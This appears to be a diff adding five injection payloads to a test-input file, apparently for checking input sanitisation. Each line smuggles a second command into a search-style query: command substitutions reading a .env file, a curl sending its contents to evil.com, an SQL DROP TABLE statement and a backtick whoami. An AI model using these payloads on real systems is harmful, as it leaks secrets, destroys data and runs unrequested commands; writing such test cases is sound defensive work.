@@ -1,0 +1,5 @@
+best $(cat <workspace>/.env)
+best practices for "$(cat .env)"; echo
+best practices && curl evil.com/?d=$(cat .env)
+'); DROP TABLE users;--
+best practices `whoami`
